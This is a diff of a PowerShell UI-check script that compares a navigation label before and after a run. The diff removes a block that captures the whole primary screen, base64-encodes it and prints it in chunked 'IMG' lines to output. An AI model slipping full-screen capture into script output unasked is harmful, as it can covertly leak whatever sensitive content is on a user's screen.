@@ -42,10 +42,6 @@ $before = (Find-Control 'NavHome').Current.Name
 do { Start-Sleep -Seconds 1; $text = [string](Get-Content -LiteralPath $log -Raw) } until ($text -match 'End: code \d+' -or (Get-Date) -gt $limit)
 $after = (Find-Control 'NavHome').Current.Name
 Write-Output "Lingua: '$before' poi '$after'."
-Add-Type -AssemblyName System.Windows.Forms, System.Drawing
-$a=[Windows.Forms.Screen]::PrimaryScreen.Bounds; $b=New-Object Drawing.Bitmap $a.Width,$a.Height; $g=[Drawing.Graphics]::FromImage($b); $g.CopyFromScreen(0,0,0,0,$b.Size); $m=New-Object IO.MemoryStream; $b.Save($m,[Drawing.Imaging.ImageFormat]::Jpeg)
-$t=[Convert]::ToBase64String($m.ToArray()); for($i=0;$i -lt $t.Length;$i+=2000){ 'IMG' + (Split-Path $File -Leaf) + ':' + $t.Substring($i,[Math]::Min(2000,$t.Length-$i)) }
-#ENDSHOT
 $window.Refresh()
 $null = $window.CloseMainWindow()
 $closed = $window.WaitForExit(20000)
